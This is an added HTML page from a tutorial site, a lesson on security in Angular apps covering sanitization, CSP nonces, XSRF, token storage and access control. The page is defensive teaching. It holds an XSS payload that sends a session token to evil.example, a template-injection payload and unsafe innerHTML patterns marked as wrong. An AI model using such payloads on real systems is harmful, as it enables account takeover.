@@ -1,0 +1,597 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Security in Angular · Angular · Exec Recall</title>
+  <meta name="description" content="What Angular protects you from automatically and what it does not: contextual escaping and sanitization, the danger of bypassSecurityTrust, Trusted Types…">
+  <link rel="canonical" href="https://execrecall.vercel.app/angular/security-in-angular/">
+  <meta property="og:type" content="article">
+  <meta property="og:site_name" content="Exec Recall">
+  <meta property="og:title" content="Security in Angular · Angular · Exec Recall">
+  <meta property="og:description" content="What Angular protects you from automatically and what it does not: contextual escaping and sanitization, the danger of bypassSecurityTrust, Trusted Types…">
+  <meta property="og:url" content="https://execrecall.vercel.app/angular/security-in-angular/">
+  <meta property="og:locale" content="en_US">
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="Security in Angular · Angular · Exec Recall">
+  <meta name="twitter:description" content="What Angular protects you from automatically and what it does not: contextual escaping and sanitization, the danger of bypassSecurityTrust, Trusted Types…">
+  <meta name="author" content="Rohit R">
+  <meta property="article:modified_time" content="2026-12-08">
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://execrecall.vercel.app/"},{"@type":"ListItem","position":2,"name":"Angular","item":"https://execrecall.vercel.app/angular/"},{"@type":"ListItem","position":3,"name":"Security in Angular","item":"https://execrecall.vercel.app/angular/security-in-angular/"}]}</script>
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"Security in Angular","description":"What Angular protects you from automatically and what it does not: contextual escaping and sanitization, the danger of bypassSecurityTrust, Trusted Types…","url":"https://execrecall.vercel.app/angular/security-in-angular/","dateModified":"2026-12-08","inLanguage":"en","isPartOf":{"@type":"WebSite","name":"Exec Recall","url":"https://execrecall.vercel.app/"},"author":{"@type":"Person","name":"Rohit R"}}</script>
+  <meta name="er-root" content="../../">
+  <meta name="theme-color" content="#7c3aed">
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><rect width='32' height='32' rx='8' fill='%236366f1'/><text x='16' y='22' font-size='16' font-family='Arial' font-weight='700' fill='white' text-anchor='middle'>ER</text></svg>">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+  <link id="hljs-theme" rel="stylesheet" href="../../assets/vendor/hljs-light.css">
+  <link rel="stylesheet" href="../../assets/style.css">
+  <script>
+    // apply saved theme before paint
+    try { if ((localStorage.getItem("tn-theme") || (matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light")) === "dark") document.documentElement.dataset.theme = "dark"; } catch (e) {}
+  </script>
+  <script>
+    // Vercel Web Analytics (https://vercel.com/docs/analytics/quickstart); only loads on the live https site
+    window.va = window.va || function () { (window.vaq = window.vaq || []).push(arguments); };
+    if (location.protocol === "https:" && !/^(localhost|127.0.0.1)$/.test(location.hostname)) {
+      var va = document.createElement("script"); va.defer = true; va.src = "/_vercel/insights/script.js"; document.head.appendChild(va);
+    }
+  </script>
+</head>
+<body>
+  <header class="topbar">
+    <button class="icon-btn menu-btn" id="menuBtn" aria-label="Toggle menu">
+      <svg viewBox="0 0 24 24" width="20" height="20"><path d="M3 6h18M3 12h18M3 18h18" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+    </button>
+    <a href="../../" class="brand"><span class="brand-logo">ER</span><span class="brand-name" id="brandName">Exec Recall</span></a>
+    <nav class="tech-tabs" id="techTabs"><a class="tech-tab" href="../../csharp/">C# &amp; .NET</a><a class="tech-tab" href="../../sql/">SQL Server</a><a class="tech-tab" href="../../webapi/">Web API</a><a class="tech-tab" href="../../efcore/">EF Core</a><a class="tech-tab" href="../../design-patterns/">Patterns</a><a class="tech-tab" href="../../dsa/">DSA</a><a class="tech-tab" href="../../system-design/">System Design</a><a class="tech-tab" href="../../javascript/">JS</a><a class="tech-tab" href="../../react/">React</a><a class="tech-tab active" href="../../angular/">Angular</a><a class="tech-tab" href="../../projects/">Projects</a></nav>
+    <button class="search-trigger" id="searchBtn" aria-label="Search notes (Ctrl K)" title="Search notes (Ctrl K)">
+      <svg viewBox="0 0 24 24" width="16" height="16"><circle cx="11" cy="11" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path d="m20 20-3.5-3.5" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+      <span>Search notes</span><kbd>Ctrl K</kbd>
+    </button>
+    <a class="icon-btn gh-link" href="https://github.com/rohit-rambade/exec-recall" target="_blank" rel="noopener" aria-label="Contribute on GitHub" title="Contribute on GitHub"><svg viewBox="0 0 16 16" width="18" height="18" aria-hidden="true"><path fill="currentColor" d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"/></svg></a>
+    <button class="icon-btn" id="themeBtn" aria-label="Toggle theme">
+      <svg class="sun" viewBox="0 0 24 24" width="18" height="18"><circle cx="12" cy="12" r="4" fill="currentColor"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+      <svg class="moon" viewBox="0 0 24 24" width="18" height="18"><path d="M21 12.8A9 9 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8z" fill="currentColor"/></svg>
+    </button>
+  </header>
+
+  <div class="layout">
+    <aside class="sidebar" id="sidebar"><div class="side-head"><span class="tech-icon">NG</span><span><h3>Angular</h3></span></div>
+      <ul class="side-list"><li><a href="../../angular/introduction-to-angular/"><span>Introduction to Angular</span></a></li><li><a href="../../angular/typescript-for-angular/"><span>TypeScript for Angular</span></a></li><li><a href="../../angular/setup-and-the-angular-cli/"><span>Setup &amp; the Angular CLI</span></a></li><li><a href="../../angular/components-and-templates/"><span>Components &amp; Templates</span></a></li><li><a href="../../angular/data-binding/"><span>Data Binding</span></a></li><li><a href="../../angular/built-in-control-flow-and-directives/"><span>Built-in Control Flow &amp; Directives</span></a></li><li><a href="../../angular/component-communication/"><span>Component Communication</span></a></li><li><a href="../../angular/pipes/"><span>Pipes</span></a></li><li><a href="../../angular/signals/"><span>Signals</span></a></li><li><a href="../../angular/services-and-dependency-injection/"><span>Services &amp; Dependency Injection</span></a></li><li><a href="../../angular/lifecycle-hooks/"><span>Lifecycle Hooks</span></a></li><li><a href="../../angular/change-detection/"><span>Change Detection</span></a></li><li><a href="../../angular/routing-and-navigation/"><span>Routing &amp; Navigation</span></a></li><li><a href="../../angular/route-guards-and-resolvers/"><span>Route Guards &amp; Resolvers</span></a></li><li><a href="../../angular/httpclient-and-calling-rest-apis/"><span>HttpClient &amp; Calling REST APIs</span></a></li><li><a href="../../angular/http-interceptors/"><span>HTTP Interceptors</span></a></li><li><a href="../../angular/rxjs-essentials-for-angular/"><span>RxJS Essentials for Angular</span></a></li><li><a href="../../angular/template-driven-forms/"><span>Template-Driven Forms</span></a></li><li><a href="../../angular/reactive-forms/"><span>Reactive Forms</span></a></li><li><a href="../../angular/state-management/"><span>State Management</span></a></li><li><a href="../../angular/authentication-and-authorization/"><span>Authentication &amp; Authorization</span></a></li><li><a href="../../angular/custom-directives/"><span>Custom Directives</span></a></li><li><a href="../../angular/dynamic-components-and-deferrable-views/"><span>Dynamic Components &amp; Deferrable Views</span></a></li><li><a href="../../angular/angular-material-and-cdk/"><span>Angular Material &amp; CDK</span></a></li><li><a href="../../angular/styling-and-theming/"><span>Styling &amp; Theming</span></a></li><li><a href="../../angular/performance-optimization/"><span>Performance Optimization</span></a></li><li><a href="../../angular/server-side-rendering-and-hydration/"><span>Server-Side Rendering &amp; Hydration</span></a></li><li><a href="../../angular/testing-angular-apps/"><span>Testing Angular Apps</span></a></li><li><a href="../../angular/accessibility-and-internationalization/"><span>Accessibility &amp; Internationalization</span></a></li><li><a href="../../angular/security-in-angular/" class="active"><span>Security in Angular</span></a></li><li><a href="../../angular/building-and-deploying/"><span>Building &amp; Deploying</span></a></li><li><a href="../../angular/migrating-legacy-angular/"><span>Migrating Legacy Angular</span></a></li><li><a href="../../angular/capstone-claims-portal-with-angular/"><span>Capstone: Claims Portal with Angular</span></a></li><li><a href="../../angular/angular-vs-react-side-by-side/"><span>Angular vs React Side by Side</span></a></li><li><a href="../../angular/angular-interview-questions-and-practice/"><span>Angular Interview Questions &amp; Practice</span></a></li></ul></aside>
+    <div class="main-col">
+      <main class="main" id="main"><div class="article"><div class="crumbs"><a href="../../">Home</a><span>/</span><a href="../../angular/">Angular</a><span>/</span><span>Security in Angular</span></div>
+          <article class="md" id="md"><h1>Security in Angular</h1>
+<p>What Angular protects you from automatically and what it does not: contextual escaping and sanitization, the danger of <code>bypassSecurityTrust*</code>, Trusted Types, Content Security Policy with nonces, XSRF protection with ASP.NET Core, token storage, template injection, third-party scripts, dependency auditing, and why route guards are not a security boundary.</p>
+<h2>1. The Front-End Threat Model</h2>
+<p>Everything in the browser is under the user&#39;s control: they can read your bundles, edit memory, replay requests and call the API directly. So:</p>
+<ul>
+<li><strong>The server is the security boundary.</strong> The ASP.NET Core Claims API must authenticate every request, authorise every action (only <code>ClaimsOfficer</code>/<code>Admin</code> can approve), and validate every input.</li>
+<li><strong>The front end&#39;s job</strong> is to not make things worse: avoid XSS, protect tokens, avoid leaking data, and help the server with XSRF and CSP.</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>Threat</th>
+<th>Angular helps by</th>
+<th>You must still</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>XSS (cross-site scripting)</td>
+<td>Escaping interpolation, sanitizing HTML/URLs/styles</td>
+<td>Never bypass sanitization with untrusted data; add CSP</td>
+</tr>
+<tr>
+<td>CSRF / XSRF</td>
+<td><code>HttpClient</code> XSRF cookie-to-header support</td>
+<td>Configure the server to validate; use SameSite cookies</td>
+</tr>
+<tr>
+<td>Token theft</td>
+<td>Nothing directly</td>
+<td>Choose storage carefully; short-lived tokens</td>
+</tr>
+<tr>
+<td>Template injection</td>
+<td>AOT compilation (no runtime template compiler)</td>
+<td>Never build templates from user input</td>
+</tr>
+<tr>
+<td>Supply chain</td>
+<td>Nothing directly</td>
+<td>Audit dependencies, lock files, SRI</td>
+</tr>
+<tr>
+<td>Broken access control</td>
+<td>Guards improve UX only</td>
+<td>Enforce on the API</td>
+</tr>
+</tbody></table>
+<p><strong>Coming from C#:</strong> Razor encodes <code>@model.Name</code> by default and <code>Html.Raw</code> bypasses it. Angular is the same: <code>{{ }}</code> encodes, and <code>bypassSecurityTrustHtml</code> is the <code>Html.Raw</code> you should rarely use.</p>
+<h2>2. Built-in XSS Protection</h2>
+<p>Angular treats <strong>all values as untrusted by default</strong>. How a value is made safe depends on where it is bound (the security context).</p>
+<table>
+<thead>
+<tr>
+<th>Context</th>
+<th>Example binding</th>
+<th>What Angular does</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Text / interpolation</td>
+<td><code>{{ claim.patientName }}</code></td>
+<td>Sets <code>textContent</code>: HTML is shown as text, never parsed</td>
+</tr>
+<tr>
+<td>Attribute / property (normal)</td>
+<td><code>[title]=&quot;name&quot;</code></td>
+<td>Set as a property value; no parsing</td>
+</tr>
+<tr>
+<td>HTML</td>
+<td><code>[innerHTML]=&quot;notes&quot;</code></td>
+<td><strong>Sanitizes</strong>: removes <code>&lt;script&gt;</code>, event handlers (<code>onerror</code>), <code>javascript:</code> URLs, unknown dangerous elements</td>
+</tr>
+<tr>
+<td>URL</td>
+<td><code>[href]=&quot;link&quot;</code>, <code>[src]=&quot;img&quot;</code></td>
+<td><strong>Sanitizes</strong>: unsafe schemes like <code>javascript:</code> are prefixed with <code>unsafe:</code></td>
+</tr>
+<tr>
+<td>Style</td>
+<td><code>[style]=&quot;...&quot;</code></td>
+<td>Values are set through the CSSOM (<code>style.setProperty</code>), not as raw CSS text</td>
+</tr>
+<tr>
+<td>Resource URL</td>
+<td><code>&lt;iframe [src]&gt;</code>, <code>&lt;script [src]&gt;</code></td>
+<td><strong>Blocked</strong> unless explicitly trusted: Angular cannot sanitize code</td>
+</tr>
+</tbody></table>
+<p>When Angular modifies a value it logs a dev-mode warning: &quot;WARNING: sanitizing HTML stripped some content&quot;.</p>
+<p><strong>Why this works:</strong> templates are compiled ahead of time; data is only ever placed into the DOM through these safe sinks. As long as you use Angular bindings, data cannot become code.</p>
+<h2>3. A Malicious Patient Name</h2>
+<p>An attacker submits a claim with this patient name through the API:</p>
+<pre><code class="language-text">Ravi &lt;img src=x onerror=&quot;fetch(&#39;https://evil.example/steal?t=&#39;+sessionStorage.getItem(&#39;accessToken&#39;))&quot;&gt;
+</code></pre>
+<p><strong>Interpolation: safe</strong></p>
+<pre><code class="language-html">&lt;td&gt;{{ claim.patientName }}&lt;/td&gt;
+</code></pre>
+<p>Renders literally as text: <code>Ravi &lt;img src=x onerror=...&gt;</code>. No image, no script.</p>
+<p><strong><code>[innerHTML]</code>: sanitized</strong></p>
+<pre><code class="language-html">&lt;td [innerHTML]=&quot;claim.patientName&quot;&gt;&lt;/td&gt;
+</code></pre>
+<p>Angular keeps <code>Ravi &lt;img src=&quot;x&quot;&gt;</code> but strips the <code>onerror</code> attribute. No script runs. (The broken image still appears, which is why you should not use <code>innerHTML</code> for plain data at all.)</p>
+<p><strong>Direct DOM access: vulnerable</strong></p>
+<pre><code class="language-ts">// NEVER do this
+this.el.nativeElement.innerHTML = claim.patientName;          // executes onerror
+this.renderer.setProperty(el, &#39;innerHTML&#39;, claim.patientName); // also unsanitized
+document.write(...);                                          // same
+</code></pre>
+<p>Angular cannot protect code that bypasses its bindings. <code>ElementRef.nativeElement</code> and <code>Renderer2.setProperty</code> with <code>innerHTML</code> are both raw sinks.</p>
+<p><strong>Bypassed sanitization: vulnerable</strong></p>
+<pre><code class="language-ts">// NEVER do this with user data
+safeName = this.sanitizer.bypassSecurityTrustHtml(claim.patientName);
+</code></pre>
+<pre><code class="language-html">&lt;td [innerHTML]=&quot;safeName&quot;&gt;&lt;/td&gt;   &lt;!-- onerror runs; token stolen --&gt;
+</code></pre>
+<p><strong>Defence in depth:</strong> the API should also validate input (a patient name should match a reasonable pattern) and encode on output in any server-rendered views or emails.</p>
+<h2>4. <code>DomSanitizer</code> and <code>bypassSecurityTrust*</code></h2>
+<p><code>DomSanitizer</code> has two kinds of methods.</p>
+<table>
+<thead>
+<tr>
+<th>Method</th>
+<th>Does</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>sanitize(SecurityContext.HTML, value)</code></td>
+<td>Cleans a value, the same way bindings do; use when you need a sanitized string in code</td>
+</tr>
+<tr>
+<td><code>bypassSecurityTrustHtml(value)</code></td>
+<td>Marks a value as trusted: Angular will <strong>not</strong> sanitize it</td>
+</tr>
+<tr>
+<td><code>bypassSecurityTrustUrl</code> / <code>ResourceUrl</code> / <code>Style</code> / <code>Script</code></td>
+<td>Same for other contexts</td>
+</tr>
+</tbody></table>
+<p><strong>When bypassing is acceptable:</strong> the value is a constant you wrote, or comes from a fully trusted source and has already been sanitized by a robust library. Example: embedding a fixed report URL in an iframe.</p>
+<pre><code class="language-ts">import { Component, inject } from &#39;@angular/core&#39;;
+import { DomSanitizer, SafeResourceUrl } from &#39;@angular/platform-browser&#39;;
+
+@Component({
+  selector: &#39;app-claim-report&#39;,
+  template: `&lt;iframe [src]=&quot;reportUrl&quot; title=&quot;Monthly claims report&quot;&gt;&lt;/iframe&gt;`,
+})
+export class ClaimReportComponent {
+  private sanitizer = inject(DomSanitizer);
+  // Constant, allow-listed origin. Never concatenate user input into this.
+  reportUrl: SafeResourceUrl = this.sanitizer.bypassSecurityTrustResourceUrl(
+    &#39;https://reports.internal.example/embed/claims-monthly&#39;,
+  );
+}
+</code></pre>
+<p><strong>Rich text from users (claim notes with formatting):</strong> let Angular&#39;s <code>[innerHTML]</code> sanitizer handle it, or sanitize with DOMPurify and then trust:</p>
+<pre><code class="language-ts">import DOMPurify from &#39;dompurify&#39;;
+
+notesHtml = computed(() =&gt;
+  this.sanitizer.bypassSecurityTrustHtml(
+    DOMPurify.sanitize(this.claim().notes ?? &#39;&#39;, { ALLOWED_TAGS: [&#39;b&#39;, &#39;i&#39;, &#39;p&#39;, &#39;ul&#39;, &#39;li&#39;, &#39;br&#39;] }),
+  ),
+);
+</code></pre>
+<p><strong>Code review rule:</strong> every <code>bypassSecurityTrust*</code> call needs a comment explaining why the input is trusted. Search for them in reviews: <code>grep -r &quot;bypassSecurityTrust&quot; src/</code>.</p>
+<h2>5. Trusted Types</h2>
+<p>Trusted Types is a browser feature (Chromium-based browsers, with growing support elsewhere) that makes dangerous DOM sinks like <code>innerHTML</code> reject plain strings. Only values created by an approved <strong>policy</strong> are accepted. It turns DOM XSS into a policy violation instead of an exploit.</p>
+<p>Angular supports Trusted Types: its sanitizer and bypass methods create values through policies named <code>angular</code> and <code>angular#bypass-security</code>.</p>
+<pre><code class="language-text">Content-Security-Policy: trusted-types angular angular#bypass-security; require-trusted-types-for &#39;script&#39;;
+</code></pre>
+<ul>
+<li><code>require-trusted-types-for &#39;script&#39;</code> enforces Trusted Types for script-injection sinks.</li>
+<li>Allowing only <code>angular</code> (not <code>angular#bypass-security</code>) forbids all <code>bypassSecurityTrust*</code> calls at runtime: a strong setting if you never bypass.</li>
+<li>Policy <code>angular#unsafe-bypass</code> covers some other internal uses (hedge: check the Angular security guide for the exact policy names your version needs, e.g. for <code>@defer</code>/JIT).</li>
+<li>Start with <code>Content-Security-Policy-Report-Only</code> to see violations without breaking the app.</li>
+</ul>
+<h2>6. Content Security Policy</h2>
+<p>CSP is an HTTP response header telling the browser which sources of script, style, images and connections are allowed. Even if an attacker injects markup, inline scripts and scripts from other origins will not run.</p>
+<p><strong>A CSP for the Claims Portal (set by the web server, not Angular)</strong></p>
+<pre><code class="language-text">Content-Security-Policy:
+  default-src &#39;self&#39;;
+  script-src &#39;self&#39; &#39;nonce-{RANDOM}&#39;;
+  style-src &#39;self&#39; &#39;nonce-{RANDOM}&#39;;
+  img-src &#39;self&#39; data:;
+  connect-src &#39;self&#39; https://localhost:7080;
+  font-src &#39;self&#39;;
+  frame-ancestors &#39;none&#39;;
+  base-uri &#39;self&#39;;
+  form-action &#39;self&#39;;
+  object-src &#39;none&#39;;
+</code></pre>
+<p><strong>The nonce problem:</strong> Angular inserts inline <code>&lt;style&gt;</code> elements for component styles at runtime, and the CLI may inline critical CSS into <code>index.html</code>. A strict <code>style-src</code> without <code>&#39;unsafe-inline&#39;</code> blocks them unless they carry the nonce.</p>
+<p><strong>Angular&#39;s nonce support (v16+; hedge on details per version)</strong></p>
+<pre><code class="language-html">&lt;!-- index.html: server replaces the placeholder with a fresh random value per response --&gt;
+&lt;app-root ngCspNonce=&quot;{RANDOM}&quot;&gt;&lt;/app-root&gt;
+</code></pre>
+<pre><code class="language-ts">// Or provide it in code (e.g. when SSR generates the nonce)
+import { CSP_NONCE } from &#39;@angular/core&#39;;
+
+bootstrapApplication(AppComponent, {
+  providers: [{ provide: CSP_NONCE, useValue: globalThis.myRandomNonceValue }],
+});
+</code></pre>
+<p>Angular then adds <code>nonce=&quot;...&quot;</code> to the <code>&lt;style&gt;</code> elements it creates. Recent CLI versions can also add the nonce to the inline critical-CSS and event-replay scripts when <code>ngCspNonce</code> is present, and can generate <strong>hash-based</strong> CSP for prerendered/SSR pages (an <code>autoCsp</code> option in v20, experimental; hedge).</p>
+<p><strong>Rules</strong></p>
+<ul>
+<li>The nonce must be random and <strong>unique per response</strong>; a fixed nonce in a static <code>index.html</code> defeats the purpose. That needs a server (Nginx <code>sub_filter</code>, ASP.NET Core middleware, or Angular SSR) to inject it.</li>
+<li>Avoid <code>&#39;unsafe-eval&#39;</code>: AOT-compiled Angular does not need it.</li>
+<li>The inline theme script from Styling &amp; Theming needs the nonce or a <code>&#39;sha256-...&#39;</code> hash.</li>
+<li><code>frame-ancestors &#39;none&#39;</code> also prevents clickjacking (older equivalent: <code>X-Frame-Options: DENY</code>).</li>
+</ul>
+<h2>7. XSRF Protection in <code>HttpClient</code></h2>
+<p><strong>CSRF</strong> tricks a logged-in user&#39;s browser into sending a request to your API with their cookies. It matters when <strong>cookies</strong> carry authentication. If the API uses bearer tokens in an <code>Authorization</code> header (as the Claims Portal does), the browser never attaches them automatically, so classic CSRF does not apply.</p>
+<p>When you do use cookie auth (for example a BFF pattern), Angular&#39;s <code>HttpClient</code> implements the double-submit pattern:</p>
+<ol>
+<li>Server sets a readable cookie (default name <code>XSRF-TOKEN</code>).</li>
+<li>On mutating requests (<code>POST</code>, <code>PUT</code>, <code>DELETE</code>, <code>PATCH</code>) to <strong>relative URLs</strong> (same origin), Angular reads the cookie and sends header <code>X-XSRF-TOKEN</code>.</li>
+<li>Server compares the header with the token it expects.</li>
+</ol>
+<pre><code class="language-ts">// app.config.ts
+provideHttpClient(
+  withInterceptors([authInterceptor]),
+  withXsrfConfiguration({
+    cookieName: &#39;XSRF-TOKEN&#39;,          // default
+    headerName: &#39;X-XSRF-TOKEN&#39;,        // default
+  }),
+  // withNoXsrfProtection(),           // turn it off (only if not using cookies)
+);
+</code></pre>
+<p><strong>ASP.NET Core antiforgery uses different defaults</strong>, so align the names:</p>
+<pre><code class="language-csharp">// Program.cs (Claims API)
+builder.Services.AddAntiforgery(o =&gt; o.HeaderName = &quot;X-XSRF-TOKEN&quot;);
+
+app.MapGet(&quot;/api/antiforgery&quot;, (IAntiforgery af, HttpContext ctx) =&gt;
+{
+    var tokens = af.GetAndStoreTokens(ctx);
+    ctx.Response.Cookies.Append(&quot;XSRF-TOKEN&quot;, tokens.RequestToken!,
+        new CookieOptions { HttpOnly = false, Secure = true, SameSite = SameSiteMode.Strict });
+    return Results.NoContent();
+});
+</code></pre>
+<table>
+<thead>
+<tr>
+<th></th>
+<th>Angular default</th>
+<th>ASP.NET Core default</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Cookie read by JS</td>
+<td><code>XSRF-TOKEN</code></td>
+<td>You append it yourself (antiforgery&#39;s own cookie is <code>.AspNetCore.Antiforgery.*</code>, HttpOnly)</td>
+</tr>
+<tr>
+<td>Header</td>
+<td><code>X-XSRF-TOKEN</code></td>
+<td><code>RequestVerificationToken</code> (change with <code>HeaderName</code>)</td>
+</tr>
+</tbody></table>
+<ul>
+<li>Angular <strong>does not</strong> send the header for absolute URLs (<code>https://localhost:7080/api/...</code>), to avoid leaking the token to other origins. With a cross-origin API, either serve the API under the same origin via a proxy, or attach the header in your own interceptor for your API&#39;s origin only.</li>
+<li><code>SameSite=Lax</code>/<code>Strict</code> cookies already block most CSRF; XSRF tokens are the second layer.</li>
+</ul>
+<h2>8. Safe Token Storage</h2>
+<table>
+<thead>
+<tr>
+<th>Storage</th>
+<th>XSS can read it?</th>
+<th>CSRF risk</th>
+<th>Survives reload</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Memory (service field / signal)</td>
+<td>Only while the page runs</td>
+<td>No</td>
+<td>No</td>
+<td>Safest for access tokens; refresh on reload</td>
+</tr>
+<tr>
+<td><code>sessionStorage</code></td>
+<td>Yes</td>
+<td>No</td>
+<td>Per tab</td>
+<td>Common compromise</td>
+</tr>
+<tr>
+<td><code>localStorage</code></td>
+<td>Yes</td>
+<td>No</td>
+<td>Yes, indefinitely</td>
+<td>Easiest to steal and longest-lived; avoid for tokens</td>
+</tr>
+<tr>
+<td>HttpOnly <code>Secure</code> <code>SameSite</code> cookie</td>
+<td>No</td>
+<td>Yes (mitigate with SameSite + XSRF)</td>
+<td>Yes</td>
+<td>Best for refresh tokens; needs same-site API or BFF</td>
+</tr>
+</tbody></table>
+<p><strong>Recommended for the Claims Portal</strong></p>
+<ul>
+<li>Access token (short-lived, e.g. 15 min) in memory in <code>AuthService</code>.</li>
+<li>Refresh token in an HttpOnly, Secure, SameSite=Strict cookie set by the API; <code>POST /api/auth/refresh</code> gets a new access token on startup and before expiry.</li>
+<li>Or use a <strong>BFF</strong> (backend-for-frontend): the server holds tokens and the browser only has a session cookie. This is what many security teams now recommend for SPAs.</li>
+<li>Whatever you choose, XSS defeats it eventually (an attacker running script can make requests as the user). Preventing XSS is the real protection.</li>
+<li>Clear tokens and cached data on logout; never put tokens in URLs (they end up in logs and the <code>Referer</code> header).</li>
+</ul>
+<p>Details of the login flow are in Authentication &amp; Authorization.</p>
+<h2>9. Avoiding Template Injection</h2>
+<p>Angular&#39;s AOT compiler turns templates into JavaScript at build time. Production apps do not ship the template compiler, so user input cannot become a template... unless you deliberately reintroduce it.</p>
+<p><strong>Never:</strong></p>
+<ul>
+<li>Build a component&#39;s <code>template</code> string from user input and compile it at runtime (JIT compilation with <code>@angular/compiler</code> in the browser).</li>
+<li>Render server-generated HTML that contains <code>{{ }}</code> through any Angular compiler.</li>
+<li>Use server-side templating (Razor, etc.) to inject user data inside the Angular template in <code>index.html</code> (an attacker&#39;s <code>{{ constructor.constructor(&#39;alert(1)&#39;)() }}</code> style payload targets exactly this mix of server templates and client templates).</li>
+</ul>
+<p><strong>Do:</strong></p>
+<ul>
+<li>Keep templates static; put user data only in bindings.</li>
+<li>For dynamic UIs, choose from known components (<code>NgComponentOutlet</code>, <code>ViewContainerRef.createComponent</code>) based on data, never generate markup.</li>
+<li>Treat markdown or rich text as data: render to HTML with a library, then let Angular sanitize it.</li>
+</ul>
+<h2>10. Third-Party Scripts and SRI</h2>
+<p>Every script you load (analytics, chat widgets, CDN libraries) runs with full access to your page, including tokens in memory.</p>
+<ul>
+<li>Prefer bundling npm packages over CDN <code>&lt;script&gt;</code> tags.</li>
+<li>For unavoidable CDN scripts, use <strong>Subresource Integrity</strong> so a tampered file is rejected:</li>
+</ul>
+<pre><code class="language-html">&lt;script src=&quot;https://cdn.example.com/widget.min.js&quot;
+        integrity=&quot;sha384-AbC123...base64hash&quot;
+        crossorigin=&quot;anonymous&quot;&gt;&lt;/script&gt;
+</code></pre>
+<ul>
+<li>The CLI can add SRI to your own bundles: <code>&quot;subresourceIntegrity&quot;: true</code> in the build options (useful when bundles are served from a CDN).</li>
+<li>Keep third-party scripts off sensitive pages (approve/reject screens) and restrict them with CSP <code>script-src</code>.</li>
+<li>Review what data analytics tools collect: claim and patient data is sensitive health information (DPDP Act in India).</li>
+</ul>
+<h2>11. Dependency Auditing</h2>
+<pre><code class="language-bash">npm audit                         # known vulnerabilities in the dependency tree
+npm audit --omit=dev              # only production dependencies
+npm outdated                      # what&#39;s behind
+ng update                         # Angular packages with migrations
+npm ci                            # install exactly from package-lock.json in CI
+</code></pre>
+<ul>
+<li>Commit <code>package-lock.json</code> and use <code>npm ci</code> in pipelines.</li>
+<li>Enable Dependabot or Renovate for update pull requests, and GitHub&#39;s secret scanning.</li>
+<li>Stay on a supported Angular version: each major gets about 18 months of support (6 months active, 12 months LTS). Security fixes only land in supported versions.</li>
+<li>Be wary of tiny, unmaintained packages; each is a supply-chain risk. Check download counts, maintainers and recent activity.</li>
+</ul>
+<h2>12. Route Guards Are UX, Not Security</h2>
+<pre><code class="language-ts">export const officerGuard: CanActivateFn = () =&gt;
+  inject(AuthService).hasRole(&#39;ClaimsOfficer&#39;) || inject(Router).createUrlTree([&#39;/forbidden&#39;]);
+</code></pre>
+<p>This guard stops a Viewer from <strong>seeing</strong> the approve screen. It does not stop them from:</p>
+<ul>
+<li>Editing the JavaScript in DevTools to return <code>true</code>.</li>
+<li>Calling <code>POST https://localhost:7080/api/claims/1002/approve</code> with curl and their own token.</li>
+<li>Downloading the lazy chunk and reading its code.</li>
+</ul>
+<p><strong>So the API must enforce the same rule:</strong></p>
+<pre><code class="language-csharp">app.MapPost(&quot;/api/claims/{id}/approve&quot;, ApproveClaim)
+   .RequireAuthorization(p =&gt; p.RequireRole(&quot;ClaimsOfficer&quot;, &quot;Admin&quot;));
+</code></pre>
+<p>Also: hiding a button with <code>@if (auth.hasRole(&#39;ClaimsOfficer&#39;))</code> is a UX choice, not access control. Never ship secrets (API keys with write access, connection strings) in <code>environment.ts</code>: everything in the bundle is public. Lazy chunks are downloadable by anyone who knows the URL, so do not put sensitive logic or data in them.</p>
+<h2>13. Security Checklist</h2>
+<table>
+<thead>
+<tr>
+<th>Area</th>
+<th>Check</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>XSS</td>
+<td>Use <code>{{ }}</code> and bindings; no <code>nativeElement.innerHTML</code>, <code>document.write</code> or <code>Renderer2.setProperty(el, &#39;innerHTML&#39;)</code> with data</td>
+</tr>
+<tr>
+<td>Sanitization</td>
+<td>Every <code>bypassSecurityTrust*</code> call reviewed and justified; never with user input</td>
+</tr>
+<tr>
+<td>Rich text</td>
+<td>Sanitized by Angular or DOMPurify with an allow-list</td>
+</tr>
+<tr>
